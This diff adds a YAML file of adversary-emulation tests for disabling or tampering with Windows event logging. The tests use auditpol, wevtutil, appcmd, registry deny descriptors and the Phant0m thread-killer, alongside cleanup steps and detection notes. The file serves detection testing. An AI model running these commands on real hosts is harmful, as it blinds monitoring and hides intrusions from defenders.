@@ -1,0 +1,573 @@
+attack_technique: T1685.001
+display_name: 'Disable or Modify Tools: Disable or Modify Windows Event Log'
+tactics:
+  - defense-impairment
+description: |
+  Adversaries stop Windows from recording what they do: turning audit policy categories off, disabling individual event log channels, changing who may read a log, turning off application logs such as IIS, or killing the Event Log service's threads so nothing is written while the service still appears to run.
+
+  Because these changes remove the evidence detections rely on, the most reliable signals are the changes themselves (audit policy events 4719 and 4912, registry writes to event log keys) and a sudden drop in a host's log volume in the SIEM.
+defenses:
+  - Forwarding logs off the host in near real time, so what was logged before the change survives.
+  - Alerting when a host stops sending events (heartbeat or volume monitoring).
+  - Enforcing advanced audit policy through Group Policy so local changes are reverted.
+tests:
+  - id: b219e96d-c5a6-4eba-a78c-ecccc97cb5f4
+    name: IIS HTTP logging turned off with appcmd
+    description: Turns off HTTP request logging for an IIS site with appcmd.exe, as web-shell operators do to hide
+      their requests.
+    source:
+      type: art
+      art_guid: 69435dcf-c66f-4ec0-a8b1-82beb76b34db
+      art_name: Disable Windows IIS HTTP Logging
+      changes: The site's previous dontLog value is recorded and put back (ART always sets false, which may not be
+        how the site was); marked as needing admin; skipped where IIS or the site is missing; success reads the setting
+        back; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      website_name:
+        description: IIS site to change.
+        type: string
+        default: Default Web Site
+    dependencies:
+      - check: if ((Test-Path "$env:SystemRoot\System32\inetsrv\appcmd.exe") -and (& "$env:SystemRoot\System32\inetsrv\appcmd.exe"
+          list site "#{website_name}")) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: IIS is installed and the site exists
+    execute:
+      shell: powershell
+      command: |
+        $was = & "$env:SystemRoot\System32\inetsrv\appcmd.exe" list config "#{website_name}" /section:httplogging /text:dontLog
+        if ($LASTEXITCODE -ne 0 -or -not $was) { Write-Error "could not read the site's current logging setting"; exit 1 }
+        Set-Content -Path "$env:TEMP\simtest-iis-dontlog.txt" -Value $was.Trim()
+        & "$env:SystemRoot\System32\inetsrv\appcmd.exe" set config "#{website_name}" /section:httplogging /dontLog:true
+        if ($LASTEXITCODE -ne 0) { Write-Error "appcmd failed"; exit 1 }
+        $now = (& "$env:SystemRoot\System32\inetsrv\appcmd.exe" list config "#{website_name}" /section:httplogging /text:dontLog).Trim()
+        if ($now -ne "true") { Write-Error "HTTP logging is still on (dontLog = $now)"; exit 1 }
+    success_criteria: The site's httpLogging dontLog setting is true.
+    cleanup:
+      shell: powershell
+      command: if (Test-Path "$env:TEMP\simtest-iis-dontlog.txt") { & "$env:SystemRoot\System32\inetsrv\appcmd.exe"
+        set config "#{website_name}" /section:httplogging /dontLog:$((Get-Content "$env:TEMP\simtest-iis-dontlog.txt").Trim())
+        | Out-Null }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-iis-dontlog.txt")) { exit 0 }
+        $want = (Get-Content "$env:TEMP\simtest-iis-dontlog.txt").Trim()
+        $now = (& "$env:SystemRoot\System32\inetsrv\appcmd.exe" list config "#{website_name}" /section:httplogging /text:dontLog).Trim()
+        if ($now -ne $want) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-iis-dontlog.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: appcmd.exe or WebAdministration changes to httpLogging; a web server that stops writing logs in W3SVC
+        folders; IIS-Configuration/Operational event 29.
+      false_positives: Web administrators tuning logging; it should be rare on production sites.
+    references:
+      - https://attack.mitre.org/techniques/T1685/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685.001/T1685.001.yaml
+
+  - id: 4a21912f-d533-41da-9009-1b5b899c419d
+    name: IIS HTTP logging turned off with Set-WebConfigurationProperty
+    description: Turns off HTTP request logging for an IIS site with the WebAdministration module.
+    source:
+      type: art
+      art_guid: a957fb0f-1e85-49b2-a211-413366784b1e
+      art_name: Disable Windows IIS HTTP Logging via PowerShell
+      changes: 'The site''s previous dontLog value is recorded and put back (ART always sets false, which may not
+        be how the site was); marked as needing admin; skipped where IIS or the site is missing; success reads the
+        setting back; cleanup is verified; imports WebAdministration so the IIS: drive exists.'
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      website_name:
+        description: IIS site to change.
+        type: string
+        default: Default Web Site
+    dependencies:
+      - check: if ((Test-Path "$env:SystemRoot\System32\inetsrv\appcmd.exe") -and (& "$env:SystemRoot\System32\inetsrv\appcmd.exe"
+          list site "#{website_name}")) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: IIS is installed and the site exists
+      - check: if (Get-Module -ListAvailable WebAdministration) { exit 0 } else { exit 1 }
+        shell: powershell
+        description: The WebAdministration module is installed
+    execute:
+      shell: powershell
+      command: |
+        $was = & "$env:SystemRoot\System32\inetsrv\appcmd.exe" list config "#{website_name}" /section:httplogging /text:dontLog
+        if ($LASTEXITCODE -ne 0 -or -not $was) { Write-Error "could not read the site's current logging setting"; exit 1 }
+        Set-Content -Path "$env:TEMP\simtest-iis-dontlog.txt" -Value $was.Trim()
+        Import-Module WebAdministration -ErrorAction Stop
+        Set-WebConfigurationProperty -PSPath "IIS:\Sites\#{website_name}\" -filter "system.webServer/httpLogging" -name dontLog -value $true
+        $now = (& "$env:SystemRoot\System32\inetsrv\appcmd.exe" list config "#{website_name}" /section:httplogging /text:dontLog).Trim()
+        if ($now -ne "true") { Write-Error "HTTP logging is still on (dontLog = $now)"; exit 1 }
+    success_criteria: The site's httpLogging dontLog setting is true.
+    cleanup:
+      shell: powershell
+      command: if (Test-Path "$env:TEMP\simtest-iis-dontlog.txt") { & "$env:SystemRoot\System32\inetsrv\appcmd.exe"
+        set config "#{website_name}" /section:httplogging /dontLog:$((Get-Content "$env:TEMP\simtest-iis-dontlog.txt").Trim())
+        | Out-Null }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-iis-dontlog.txt")) { exit 0 }
+        $want = (Get-Content "$env:TEMP\simtest-iis-dontlog.txt").Trim()
+        $now = (& "$env:SystemRoot\System32\inetsrv\appcmd.exe" list config "#{website_name}" /section:httplogging /text:dontLog).Trim()
+        if ($now -ne $want) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-iis-dontlog.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: appcmd.exe or WebAdministration changes to httpLogging; a web server that stops writing logs in W3SVC
+        folders; IIS-Configuration/Operational event 29. PowerShell script block logs show Set-WebConfigurationProperty.
+      false_positives: Web administrators tuning logging; it should be rare on production sites.
+    references:
+      - https://attack.mitre.org/techniques/T1685/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685.001/T1685.001.yaml
+
+  - id: 4426b8fd-9911-4160-b2d5-0d136a7c0b01
+    name: Event Log service blinded with Invoke-Phant0m
+    description: Runs Invoke-Phant0m, which finds the Event Log service inside its svchost process and kills its worker
+      threads. The service still looks Running, but no new events are written to any log. Cleanup restarts the service;
+      if logging does not come back, the host needs a reboot. Run only on lab hosts.
+    source:
+      type: art
+      art_guid: 41ac52ba-5d5e-40c0-b267-573ed90489bd
+      art_name: Kill Event Log Service Threads
+      changes: Invoke-Phant0m comes from the hash-pinned manifest (ART downloads it at run time and changes the execution
+        policy); the test first proves logging works, then proves a new event is not recorded afterwards, so success
+        means the host really was blinded; cleanup restarts the Event Log service and verifies logging works again
+        (ART only prints that a reboot is needed).
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: invoke-phant0m
+    execute:
+      shell: powershell
+      command: |
+        function Test-SimTestEventLogging {
+            $marker = "SimTest-T1685.001-" + [guid]::NewGuid().ToString()
+            eventcreate /T INFORMATION /ID 999 /L APPLICATION /SO SimTest /D $marker | Out-Null
+            for ($i = 0; $i -lt 10; $i++) {
+                Start-Sleep -Seconds 1
+                if (Get-WinEvent -FilterHashtable @{ LogName = "Application"; Id = 999; ProviderName = "SimTest" } -MaxEvents 20 -ErrorAction SilentlyContinue | Where-Object { $_.Message -like "*$marker*" }) { return $true }
+            }
+            return $false
+        }
+        if (-not (Test-SimTestEventLogging)) { Write-Error "event logging was not working before the test, so the result would mean nothing"; exit 1 }
+        Import-Module "#{tool:invoke-phant0m}" -Force
+        Invoke-Phant0m
+        if (Test-SimTestEventLogging) { Write-Error "a new event was still recorded, so the Event Log service was not blinded (blocked or fixed?)"; exit 1 }
+        Write-Output "Event logging is blind: a test event written after the attack was not recorded."
+      timeout_seconds: 600
+    success_criteria: Logging worked before; after Invoke-Phant0m runs, a new test event is not recorded.
+    cleanup:
+      shell: powershell
+      command: |
+        Restart-Service -Name EventLog -Force -ErrorAction SilentlyContinue
+        Start-Sleep -Seconds 5
+        Get-Service | Where-Object { $_.StartType -eq "Automatic" -and $_.Status -ne "Running" -and $_.DependentServices.Count -ge 0 -and ($_.ServicesDependedOn | Where-Object Name -eq "EventLog") } | Start-Service -ErrorAction SilentlyContinue
+      verify: |
+        function Test-SimTestEventLogging {
+            $marker = "SimTest-T1685.001-" + [guid]::NewGuid().ToString()
+            eventcreate /T INFORMATION /ID 999 /L APPLICATION /SO SimTest /D $marker | Out-Null
+            for ($i = 0; $i -lt 10; $i++) {
+                Start-Sleep -Seconds 1
+                if (Get-WinEvent -FilterHashtable @{ LogName = "Application"; Id = 999; ProviderName = "SimTest" } -MaxEvents 20 -ErrorAction SilentlyContinue | Where-Object { $_.Message -like "*$marker*" }) { return $true }
+            }
+            return $false
+        }
+        if (Test-SimTestEventLogging) { exit 0 }
+        Write-Error "event logging is still not working: reboot this host to bring it back"
+        exit 1
+    analyst_notes:
+      triage: Gaps in every event log at once; Security event 1100 is usually absent. Look for processes opening the
+        EventLog svchost with thread-terminate rights (Sysmon 10 with GrantedAccess 0x1fffff or 0x0001 on threads),
+        and for the hosts' log volume dropping to zero in the SIEM.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685.001/T1685.001.yaml
+      - https://github.com/hlldz/Invoke-Phant0m
+
+  - id: 559df210-1b5f-4f9d-8757-c3a0fa3e93cb
+    name: Audit policy categories turned off with auditpol
+    description: Turns off success and failure auditing for Account Logon and Logon/Logoff, and success auditing for
+      Detailed Tracking (process creation), so logons and new processes stop producing Security events.
+    source:
+      type: art
+      art_guid: 5102a3a7-e2d7-4129-9e45-f483f2e0eea8
+      art_name: Impair Windows Audit Log Policy
+      changes: The full audit policy is backed up with auditpol /backup and restored with /restore, then compared
+        with what was there (ART turns the categories fully on afterwards, which is rarely how a host was configured
+        and loses any tuning); success checks the categories are off.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-auditpol-backup.csv", "$env:TEMP\simtest-auditpol-before.txt" -ErrorAction SilentlyContinue
+        auditpol /backup /file:"$env:TEMP\simtest-auditpol-backup.csv" | Out-Null
+        if ($LASTEXITCODE -ne 0 -or -not (Test-Path "$env:TEMP\simtest-auditpol-backup.csv")) { Write-Error "could not back up the audit policy, so the test was not run"; exit 1 }
+        auditpol /get /category:* /r | Set-Content "$env:TEMP\simtest-auditpol-before.txt"
+        auditpol /set /category:"Account Logon" /success:disable /failure:disable
+        auditpol /set /category:"Logon/Logoff" /success:disable /failure:disable
+        auditpol /set /category:"Detailed Tracking" /success:disable
+        if ($LASTEXITCODE -ne 0) { Write-Error "auditpol failed"; exit 1 }
+        $logon = auditpol /get /subcategory:"Logon" /r | ConvertFrom-Csv
+        if ($logon."Inclusion Setting" -ne "No Auditing") { Write-Error "Logon auditing is still on"; exit 1 }
+    success_criteria: The three categories are no longer audited (the Logon subcategory reads No Auditing).
+    cleanup:
+      shell: powershell
+      command: if (Test-Path "$env:TEMP\simtest-auditpol-backup.csv") { auditpol /restore /file:"$env:TEMP\simtest-auditpol-backup.csv"
+        | Out-Null }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-auditpol-before.txt")) { exit 0 }
+        $before = Get-Content "$env:TEMP\simtest-auditpol-before.txt"
+        $now = auditpol /get /category:* /r
+        if (Compare-Object $before $now) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-auditpol-backup.csv", "$env:TEMP\simtest-auditpol-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Security event 4719 (system audit policy changed) and 4912 (per-user policy changed); auditpol.exe with
+        /set, /clear or /remove.
+      false_positives: Group Policy refreshes produce 4719 too; auditpol.exe run interactively is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1685/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685.001/T1685.001.yaml
+
+  - id: ef3428ac-440d-4153-b511-a1778aa18881
+    name: Audit policy cleared with auditpol /clear
+    description: Resets the whole system audit policy to No Auditing with auditpol /clear and removes every per-user
+      audit policy.
+    source:
+      type: art
+      art_guid: 913c0e4e-4b37-4b78-ad0b-90e7b25010f6
+      art_name: Clear Windows Audit Policy Config
+      changes: The full audit policy is backed up with auditpol /backup and restored with /restore, then compared
+        with what was there (ART turns the categories fully on afterwards, which is rarely how a host was configured
+        and loses any tuning); success checks no subcategory is audited any more.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    execute:
+      shell: powershell
+      command: |
+        Remove-Item "$env:TEMP\simtest-auditpol-backup.csv", "$env:TEMP\simtest-auditpol-before.txt" -ErrorAction SilentlyContinue
+        auditpol /backup /file:"$env:TEMP\simtest-auditpol-backup.csv" | Out-Null
+        if ($LASTEXITCODE -ne 0 -or -not (Test-Path "$env:TEMP\simtest-auditpol-backup.csv")) { Write-Error "could not back up the audit policy, so the test was not run"; exit 1 }
+        auditpol /get /category:* /r | Set-Content "$env:TEMP\simtest-auditpol-before.txt"
+        auditpol /clear /y
+        if ($LASTEXITCODE -ne 0) { Write-Error "auditpol /clear failed"; exit 1 }
+        auditpol /remove /allusers
+        $audited = auditpol /get /category:* /r | ConvertFrom-Csv | Where-Object { $_."Inclusion Setting" -ne "No Auditing" }
+        if ($audited) { Write-Error "some subcategories are still audited"; exit 1 }
+    success_criteria: Every audit subcategory reads No Auditing.
+    cleanup:
+      shell: powershell
+      command: if (Test-Path "$env:TEMP\simtest-auditpol-backup.csv") { auditpol /restore /file:"$env:TEMP\simtest-auditpol-backup.csv"
+        | Out-Null }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-auditpol-before.txt")) { exit 0 }
+        $before = Get-Content "$env:TEMP\simtest-auditpol-before.txt"
+        $now = auditpol /get /category:* /r
+        if (Compare-Object $before $now) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-auditpol-backup.csv", "$env:TEMP\simtest-auditpol-before.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: Security event 4719 (system audit policy changed) and 4912 (per-user policy changed); auditpol.exe with
+        /set, /clear or /remove. auditpol /clear produces a burst of 4719 events.
+      false_positives: Group Policy refreshes produce 4719 too; auditpol.exe run interactively is the signal.
+    references:
+      - https://attack.mitre.org/techniques/T1685/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685.001/T1685.001.yaml
+
+  - id: 24e252f2-e542-4156-ba4b-f3f6aa594606
+    name: Event log channel turned off with wevtutil
+    description: Turns off an event log channel (Microsoft-Windows-IKE/Operational by default) with wevtutil sl /e:false.
+    source:
+      type: art
+      art_guid: b26a3340-dad7-4360-9176-706269c74103
+      art_name: Disable Event Logging with wevtutil
+      changes: The channel's previous enabled state is recorded and put back (ART always turns it on, and the default
+        channel is off on many hosts); marked as needing admin; success reads the setting back; cleanup is verified.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: common
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    input_arguments:
+      log_name:
+        description: Event log channel to turn off.
+        type: string
+        default: Microsoft-Windows-IKE/Operational
+    execute:
+      shell: powershell
+      command: |
+        $was = (wevtutil gl "#{log_name}" | Select-String "^enabled:").ToString().Split(":")[1].Trim()
+        if (-not $was) { Write-Error "could not read the channel"; exit 1 }
+        Set-Content -Path "$env:TEMP\simtest-wevtutil-was.txt" -Value $was
+        wevtutil sl "#{log_name}" /e:false
+        if ($LASTEXITCODE -ne 0) { Write-Error "wevtutil failed"; exit 1 }
+        if ((wevtutil gl "#{log_name}" | Select-String "^enabled: false")) { exit 0 } else { Write-Error "the channel is still on"; exit 1 }
+    success_criteria: 'The channel reports enabled: false.'
+    cleanup:
+      shell: powershell
+      command: if (Test-Path "$env:TEMP\simtest-wevtutil-was.txt") { wevtutil sl "#{log_name}" /e:$((Get-Content "$env:TEMP\simtest-wevtutil-was.txt").Trim())
+        }
+      verify: |
+        if (-not (Test-Path "$env:TEMP\simtest-wevtutil-was.txt")) { exit 0 }
+        $want = (Get-Content "$env:TEMP\simtest-wevtutil-was.txt").Trim()
+        if (-not (wevtutil gl "#{log_name}" | Select-String "^enabled: $want$")) { exit 1 }
+        Remove-Item "$env:TEMP\simtest-wevtutil-was.txt" -Force
+        exit 0
+    analyst_notes:
+      triage: wevtutil sl ... /e:false command lines; channels that stop receiving events.
+      false_positives: Administrators reducing noisy channels.
+    references:
+      - https://attack.mitre.org/techniques/T1685/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685.001/T1685.001.yaml
+
+  - id: b8023733-51bc-4bc9-9f47-a3ebc4dceecf
+    name: Event Log service blinded with Phant0m.exe
+    description: Runs the compiled Phant0m tool, which kills the Event Log service's worker threads so no new events
+      are written. Cleanup restarts the service; if logging does not come back, the host needs a reboot. Run only
+      on lab hosts.
+    source:
+      type: art
+      art_guid: 3ddf3d03-f5d6-462a-ad76-2c5ff7b6d741
+      art_name: Makes Eventlog blind with Phant0m
+      changes: Phant0m.exe comes from the hash-pinned manifest; marked as needing admin (it must open the service's
+        threads); the test proves logging worked before and stopped afterwards; cleanup restarts the Event Log service
+        and verifies logging works again (ART only says to reboot).
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: true
+      network_activity: none
+    dependencies:
+      - tool: phant0m-exe
+    execute:
+      shell: powershell
+      command: |
+        function Test-SimTestEventLogging {
+            $marker = "SimTest-T1685.001-" + [guid]::NewGuid().ToString()
+            eventcreate /T INFORMATION /ID 999 /L APPLICATION /SO SimTest /D $marker | Out-Null
+            for ($i = 0; $i -lt 10; $i++) {
+                Start-Sleep -Seconds 1
+                if (Get-WinEvent -FilterHashtable @{ LogName = "Application"; Id = 999; ProviderName = "SimTest" } -MaxEvents 20 -ErrorAction SilentlyContinue | Where-Object { $_.Message -like "*$marker*" }) { return $true }
+            }
+            return $false
+        }
+        if (-not (Test-SimTestEventLogging)) { Write-Error "event logging was not working before the test, so the result would mean nothing"; exit 1 }
+        & "#{tool:phant0m-exe}"
+        if (Test-SimTestEventLogging) { Write-Error "a new event was still recorded, so the Event Log service was not blinded (blocked or fixed?)"; exit 1 }
+        Write-Output "Event logging is blind: a test event written after the attack was not recorded."
+      timeout_seconds: 600
+    success_criteria: Logging worked before; after Phant0m runs, a new test event is not recorded.
+    cleanup:
+      shell: powershell
+      command: |
+        Restart-Service -Name EventLog -Force -ErrorAction SilentlyContinue
+        Start-Sleep -Seconds 5
+        Get-Service | Where-Object { $_.StartType -eq "Automatic" -and $_.Status -ne "Running" -and $_.DependentServices.Count -ge 0 -and ($_.ServicesDependedOn | Where-Object Name -eq "EventLog") } | Start-Service -ErrorAction SilentlyContinue
+      verify: |
+        function Test-SimTestEventLogging {
+            $marker = "SimTest-T1685.001-" + [guid]::NewGuid().ToString()
+            eventcreate /T INFORMATION /ID 999 /L APPLICATION /SO SimTest /D $marker | Out-Null
+            for ($i = 0; $i -lt 10; $i++) {
+                Start-Sleep -Seconds 1
+                if (Get-WinEvent -FilterHashtable @{ LogName = "Application"; Id = 999; ProviderName = "SimTest" } -MaxEvents 20 -ErrorAction SilentlyContinue | Where-Object { $_.Message -like "*$marker*" }) { return $true }
+            }
+            return $false
+        }
+        if (Test-SimTestEventLogging) { exit 0 }
+        Write-Error "event logging is still not working: reboot this host to bring it back"
+        exit 1
+    analyst_notes:
+      triage: Gaps in every event log at once; Security event 1100 is usually absent. Look for processes opening the
+        EventLog svchost with thread-terminate rights (Sysmon 10 with GrantedAccess 0x1fffff or 0x0001 on threads),
+        and for the hosts' log volume dropping to zero in the SIEM.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685.001/T1685.001.yaml
+      - https://github.com/hlldz/Phant0m
+
+  - id: 893e90c1-f29a-40f0-9d28-249d7c41a9ba
+    name: Event log channel access denied to everyone (ChannelAccess)
+    description: Replaces the ChannelAccess security descriptor of the Task Scheduler Operational channel with one
+      that denies read access to Everyone, then restarts the Event Log service so it takes effect. Tools and analysts
+      can then no longer read that channel.
+    source:
+      type: art
+      art_guid: 8e81d090-0cd6-4d46-863c-eec11311298f
+      art_name: Modify Event Log Channel Access Permissions via Registry - PowerShell
+      changes: The runner records and restores the exact previous ChannelAccess value (ART writes a hard-coded default
+        descriptor that may not match the host); the registry path is fixed rather than an input, so the runner knows
+        exactly what to restore, then restarts the Event Log service so the restored value takes effect; success checks
+        the value was written and the service came back.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-TaskScheduler/Operational
+        value: ChannelAccess
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKLM:\SOFTWARE\Microsoft\Windows\CurrentVersion\WINEVT\Channels\Microsoft-Windows-TaskScheduler/Operational"
+        Set-ItemProperty -Path "$k" -Name "ChannelAccess" -Value "O:SYG:SYD:(D;;0x1;;;WD)"
+        Restart-Service -Name EventLog -Force -ErrorAction SilentlyContinue
+        if ((Get-ItemProperty -Path "$k").ChannelAccess -ne "O:SYG:SYD:(D;;0x1;;;WD)") { Write-Error "ChannelAccess was not changed"; exit 1 }
+        if ((Get-Service EventLog).Status -ne "Running") { Write-Error "the Event Log service did not restart"; exit 1 }
+    success_criteria: ChannelAccess holds the deny-everyone descriptor and the Event Log service is running.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved ChannelAccess value"
+      after_restore: Restart-Service -Name EventLog -Force -ErrorAction SilentlyContinue
+      verify: if ((Get-Service EventLog).Status -eq "Running") { exit 0 } else { exit 1 }
+    analyst_notes:
+      triage: Registry writes to WINEVT\Channels\*\ChannelAccess (Sysmon 13), followed by an Event Log service restart.
+      false_positives: None expected.
+    references:
+      - https://attack.mitre.org/techniques/T1685/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685.001/T1685.001.yaml
+
+  - id: 562b4189-c5f9-45bf-bb73-dc3c20a867e6
+    name: Event log access denied through the EventLog policy key (ChannelAccess)
+    description: Writes a deny-everyone ChannelAccess descriptor under the EventLog Group Policy key (HKLM\SOFTWARE\Policies\Microsoft\Windows\EventLog\Setup)
+      and restarts the Event Log service.
+    source:
+      type: art
+      art_guid: 85e6eff8-3ed4-4e03-ae50-aa6a404898a5
+      art_name: Modify Event Log Channel Access Permissions via Registry 2 - PowerShell
+      changes: The runner records the value and whether the policy key existed, and puts back exactly that (ART deletes
+        the key, which removes a real policy if one existed); the registry path is fixed rather than an input, then
+        restarts the Event Log service; success checks the value and the service.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SOFTWARE\Policies\Microsoft\Windows\EventLog\Setup
+        value: ChannelAccess
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKLM:\SOFTWARE\Policies\Microsoft\Windows\EventLog\Setup"
+        New-Item -Path "$k" -Force | Out-Null
+        Set-ItemProperty -Path "$k" -Name "ChannelAccess" -Value "O:SYG:SYD:(D;;0x1;;;WD)"
+        Restart-Service -Name EventLog -Force -ErrorAction SilentlyContinue
+        if ((Get-ItemProperty -Path "$k").ChannelAccess -ne "O:SYG:SYD:(D;;0x1;;;WD)") { Write-Error "ChannelAccess was not written"; exit 1 }
+        if ((Get-Service EventLog).Status -ne "Running") { Write-Error "the Event Log service did not restart"; exit 1 }
+    success_criteria: The policy value holds the deny-everyone descriptor and the Event Log service is running.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved ChannelAccess value"
+      after_restore: Restart-Service -Name EventLog -Force -ErrorAction SilentlyContinue
+      verify: if ((Get-Service EventLog).Status -eq "Running") { exit 0 } else { exit 1 }
+    analyst_notes:
+      triage: Registry writes under Policies\Microsoft\Windows\EventLog by anything other than Group Policy.
+      false_positives: Group Policy processing.
+    references:
+      - https://attack.mitre.org/techniques/T1685/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685.001/T1685.001.yaml
+
+  - id: bb63ea2c-55d1-4a10-95db-1670e54aae71
+    name: System event log access denied to everyone (CustomSD)
+    description: Writes a CustomSD security descriptor that denies Everyone read access to the System log. It takes
+      effect the next time the Event Log service starts.
+    source:
+      type: art
+      art_guid: a0cb81f8-44d0-4ac4-a8f3-c5c7f43a12c1
+      art_name: Modify Event Log Access Permissions via Registry - PowerShell
+      changes: The runner records and restores the exact previous value (ART deletes it, which removes a real hardening
+        setting if one existed); the registry path is fixed rather than an input; success checks the value.
+    platforms:
+      - windows
+    privilege: admin
+    prevalence: rare
+    safety:
+      risk: medium
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: none
+    registry:
+      - key: HKLM\SYSTEM\CurrentControlSet\Services\EventLog\System
+        value: CustomSD
+    execute:
+      shell: powershell
+      command: |
+        $k = "HKLM:\SYSTEM\CurrentControlSet\Services\EventLog\System"
+        Set-ItemProperty -Path "$k" -Name "CustomSD" -Value "O:SYG:SYD:(D;;0x1;;;WD)"
+        if ((Get-ItemProperty -Path "$k").CustomSD -ne "O:SYG:SYD:(D;;0x1;;;WD)") { Write-Error "CustomSD was not written"; exit 1 }
+    success_criteria: CustomSD holds the deny-everyone descriptor.
+    cleanup:
+      shell: powershell
+      command: Write-Output "The runner restores the saved CustomSD value"
+    analyst_notes:
+      triage: Registry writes to Services\EventLog\*\CustomSD (Sysmon 13).
+      false_positives: Hardening baselines set CustomSD; compare with the expected descriptor.
+    references:
+      - https://attack.mitre.org/techniques/T1685/001/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1685.001/T1685.001.yaml
